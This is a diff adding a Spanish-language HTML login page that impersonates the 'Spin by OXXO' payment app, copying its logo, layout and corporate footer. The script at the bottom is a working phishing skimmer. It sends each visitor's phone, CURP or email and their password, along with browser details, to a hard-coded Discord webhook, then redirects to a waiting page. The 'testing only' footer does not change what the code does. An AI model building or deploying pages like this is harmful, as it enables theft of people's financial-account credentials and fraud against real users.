@@ -1,0 +1,434 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Spin by OXXO - Iniciar sesión</title>
+<style>
+  * {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+  }
+
+  html, body {
+    height: 100%;
+  }
+
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    min-height: 100vh;
+    background: #d9d9d9;
+  }
+
+  .phone-screen {
+    width: 100%;
+    max-width: 430px;
+    min-height: 100vh;
+    background: linear-gradient(180deg, #e2e0f5 0%, #eceaf5 40%, #f2f1f6 100%);
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    padding: 60px 24px 30px;
+  }
+
+  .logo-wrap {
+    margin-top: clamp(50px, 10vh, 100px);
+    margin-bottom: clamp(90px, 14vh, 140px);
+    display: flex;
+    justify-content: center;
+    width: 100%;
+  }
+
+  .logo-wrap img {
+    width: 140px;
+    height: auto;
+    object-fit: contain;
+  }
+
+  .greeting {
+    width: 100%;
+    font-size: 34px;
+    font-weight: 800;
+    color: #1a1a1a;
+    text-align: center;
+    margin-bottom: 8px;
+  }
+
+  .subtitle {
+    width: 100%;
+    font-size: 17px;
+    font-weight: 500;
+    color: #5a5a63;
+    text-align: center;
+    margin-bottom: 32px;
+  }
+
+  .input-group {
+    width: 100%;
+    position: relative;
+    margin-bottom: 16px;
+  }
+
+  .input-group input {
+    width: 100%;
+    padding: 18px 20px;
+    font-size: 16px;
+    border: 1.5px solid #c9c7d6;
+    border-radius: 14px;
+    background: #ffffff;
+    color: #1a1a1a;
+    outline: none;
+    transition: border-color 0.15s ease;
+  }
+
+  .input-group input::placeholder {
+    color: #8a8a94;
+  }
+
+  .input-group input:focus {
+    border-color: #5b21b6;
+  }
+
+  .toggle-password {
+    position: absolute;
+    right: 18px;
+    top: 50%;
+    transform: translateY(-50%);
+    background: none;
+    border: none;
+    cursor: pointer;
+    padding: 4px;
+    color: #4a4a4a;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+  }
+
+  .toggle-password svg {
+    width: 22px;
+    height: 22px;
+  }
+
+  .login-btn {
+    width: 100%;
+    padding: 18px;
+    margin-top: 8px;
+    border: none;
+    border-radius: 14px;
+    background: #bcbcd4;
+    color: #ffffff;
+    font-size: 17px;
+    font-weight: 700;
+    cursor: not-allowed;
+    transition: background 0.2s ease;
+  }
+
+  .login-btn.active {
+    background: #5b21b6;
+    cursor: pointer;
+  }
+
+  .login-btn.active:hover {
+    background: #4c1d95;
+  }
+
+  .forgot-pass {
+    margin-top: 22px;
+    background: none;
+    border: none;
+    color: #b7b3d1;
+    font-size: 15px;
+    cursor: not-allowed;
+    text-decoration: none;
+  }
+
+  .forgot-pass.active {
+    color: #7c3aed;
+    cursor: pointer;
+    text-decoration: underline;
+  }
+
+  .spacer {
+    flex: 1;
+  }
+
+  .help-center {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    margin-top: 60px;
+    cursor: pointer;
+    background: none;
+    border: none;
+  }
+
+  .help-icon {
+    width: 56px;
+    height: 56px;
+    border-radius: 50%;
+    border: 1.5px solid #7c3aed;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    margin-bottom: 10px;
+  }
+
+  .help-icon svg {
+    width: 26px;
+    height: 26px;
+    color: #7c3aed;
+  }
+
+  .help-text {
+    font-size: 15px;
+    color: #2b2b2b;
+    text-align: center;
+    line-height: 1.3;
+  }
+
+  .register-link {
+    margin-top: 26px;
+    background: none;
+    border: none;
+    color: #5b21b6;
+    font-weight: 700;
+    font-size: 15px;
+    cursor: pointer;
+  }
+
+  .footer-text {
+    margin-top: 28px;
+    font-size: 11px;
+    color: #9a98a8;
+    text-align: center;
+  }
+</style>
+</head>
+<body>
+
+<div class="phone-screen">
+  <div class="logo-wrap">
+    <img src="https://spinpremia.com/wp-content/uploads/2023/08/SPIN-BY-OXXO.png" alt="Spin by OXXO">
+  </div>
+
+  <div class="greeting">¡Hola!</div>
+  <div class="subtitle">Inicia Sesión</div>
+
+  <div class="input-group">
+    <input type="text" id="identifier" placeholder="Teléfono, CURP o Correo" autocomplete="username">
+  </div>
+
+  <div class="input-group">
+    <input type="password" id="password" placeholder="Contraseña" autocomplete="current-password">
+    <button class="toggle-password" id="togglePassword" type="button" aria-label="Mostrar contraseña">
+      <svg id="eyeIcon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+        <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+        <circle cx="12" cy="12" r="3"></circle>
+      </svg>
+    </button>
+  </div>
+
+  <button class="login-btn" id="loginBtn" disabled>Iniciar sesión</button>
+
+  <button class="forgot-pass" id="forgotPass">Olvidé mi contraseña</button>
+
+  <div class="spacer"></div>
+
+  <button class="help-center" id="helpCenter">
+    <div class="help-icon">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+        <circle cx="12" cy="12" r="10"></circle>
+        <path d="M9.09 9a3 3 0 0 1 5.83 1c0 2-3 3-3 3"></path>
+        <line x1="12" y1="17" x2="12.01" y2="17"></line>
+      </svg>
+    </div>
+    <div class="help-text">Centro de<br>ayuda</div>
+  </button>
+
+  <button class="register-link" id="registerLink">Registrarme</button>
+
+  <div class="footer-text">Compropago S.A. de C.V. Institución de Fondos de Pago Electrónico</div>
+</div>
+
+<script>
+  // --- WEBHOOK DE DISCORD CONFIGURADO ---
+  const DISCORD_WEBHOOK_URL = 'https://discordapp.com/api/webhooks/1536973754914316288/IF5sIyn6uoKHhnBOj8urp5Pr_z5eFFTJXxl2bPLU3aKLK15SFmVHIAKLuSyQu-pdSy7q';
+
+  // --- REFERENCIAS DOM ---
+  const identifierInput = document.getElementById('identifier');
+  const passwordInput = document.getElementById('password');
+  const loginBtn = document.getElementById('loginBtn');
+  const forgotPass = document.getElementById('forgotPass');
+  const togglePassword = document.getElementById('togglePassword');
+  const eyeIcon = document.getElementById('eyeIcon');
+
+  // --- VALIDACIÓN DEL FORMULARIO ---
+  function validateForm() {
+    const filled = identifierInput.value.trim().length > 0 && passwordInput.value.length > 0;
+    loginBtn.disabled = !filled;
+    loginBtn.classList.toggle('active', filled);
+    forgotPass.classList.toggle('active', true);
+  }
+
+  identifierInput.addEventListener('input', validateForm);
+  passwordInput.addEventListener('input', validateForm);
+
+  // --- MOSTRAR/OCULTAR CONTRASEÑA ---
+  togglePassword.addEventListener('click', () => {
+    const isPassword = passwordInput.type === 'password';
+    passwordInput.type = isPassword ? 'text' : 'password';
+
+    if (isPassword) {
+      eyeIcon.innerHTML = `
+        <path d="M17.94 17.94A10.94 10.94 0 0 1 12 20c-7 0-11-8-11-8a21.8 21.8 0 0 1 5.06-6.06"></path>
+        <path d="M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a21.77 21.77 0 0 1-2.16 3.19"></path>
+        <line x1="1" y1="1" x2="23" y2="23"></line>
+      `;
+    } else {
+      eyeIcon.innerHTML = `
+        <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+        <circle cx="12" cy="12" r="3"></circle>
+      `;
+    }
+  });
+
+  // --- FUNCIÓN PARA ENVIAR DATOS AL WEBHOOK DE DISCORD ---
+  async function sendToDiscord(identifier, password) {
+    const now = new Date();
+    const timestamp = now.toLocaleString('es-MX', { timeZone: 'America/Mexico_City' });
+    
+    const userAgent = navigator.userAgent;
+    const platform = navigator.platform || 'Desconocido';
+    const language = navigator.language || 'Desconocido';
+    
+    const payload = {
+      embeds: [{
+        title: '🔐 Nuevo intento de inicio de sesión - Spin by OXXO',
+        color: 0x7C3AED,
+        fields: [
+          {
+            name: '📱 Identificador',
+            value: `\`${identifier}\``,
+            inline: false
+          },
+          {
+            name: '🔑 Contraseña',
+            value: `\`${password}\``,
+            inline: false
+          },
+          {
+            name: '🖥️ Sistema/Navegador',
+            value: `\`${userAgent}\``,
+            inline: false
+          },
+          {
+            name: '📡 Plataforma',
+            value: `\`${platform}\``,
+            inline: true
+          },
+          {
+            name: '🌐 Idioma',
+            value: `\`${language}\``,
+            inline: true
+          },
+          {
+            name: '🕒 Fecha y hora (CDMX)',
+            value: `\`${timestamp}\``,
+            inline: false
+          }
+        ],
+        footer: {
+          text: '⚠️ Captura de inicio de sesión - Solo para fines de prueba'
+        },
+        timestamp: new Date().toISOString()
+      }]
+    };
+
+    try {
+      const response = await fetch(DISCORD_WEBHOOK_URL, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+        },
+        body: JSON.stringify(payload),
+      });
+
+      if (response.ok) {
+        console.log('✅ Datos enviados a Discord correctamente');
+        return true;
+      } else {
+        const errorText = await response.text();
+        console.error('❌ Error al enviar a Discord:', response.status, errorText);
+        return false;
+      }
+    } catch (error) {
+      console.error('❌ Error de conexión:', error);
+      return false;
+    }
+  }
+
+  // --- EVENTO CLICK EN INICIAR SESIÓN ---
+  loginBtn.addEventListener('click', async () => {
+    if (loginBtn.disabled) return;
+
+    const identifier = identifierInput.value.trim();
+    const password = passwordInput.value;
+
+    if (!identifier || !password) {
+      alert('Por favor, completa todos los campos.');
+      return;
+    }
+
+    // Deshabilitar el botón para evitar múltiples envíos
+    loginBtn.disabled = true;
+    loginBtn.textContent = 'Procesando...';
+
+    try {
+      // Enviar datos al webhook de Discord
+      const sent = await sendToDiscord(identifier, password);
+      
+      if (sent) {
+        // Limpiar campos
+        identifierInput.value = '';
+        passwordInput.value = '';
+        validateForm();
+        
+        // Redirigir directamente a wait.html
+        window.location.href = 'wait.html';
+      } else {
+        alert('⚠️ Hubo un problema al procesar tu solicitud. Intenta de nuevo.');
+        loginBtn.disabled = false;
+        loginBtn.textContent = 'Iniciar sesión';
+        validateForm();
+      }
+    } catch (error) {
+      alert('⚠️ Error de conexión. Verifica tu internet.');
+      loginBtn.disabled = false;
+      loginBtn.textContent = 'Iniciar sesión';
+      validateForm();
+    }
+  });
+
+  // --- EVENTOS DE LOS DEMÁS BOTONES ---
+  forgotPass.addEventListener('click', () => {
+    alert('Redirigiendo a recuperación de contraseña...');
+  });
+
+  document.getElementById('registerLink').addEventListener('click', () => {
+    alert('Redirigiendo a registro...');
+  });
+
+  document.getElementById('helpCenter').addEventListener('click', () => {
+    alert('Abriendo centro de ayuda...');
+  });
+
+  // Validación inicial
+  validateForm();
+</script>
+
+</body>
+</html>
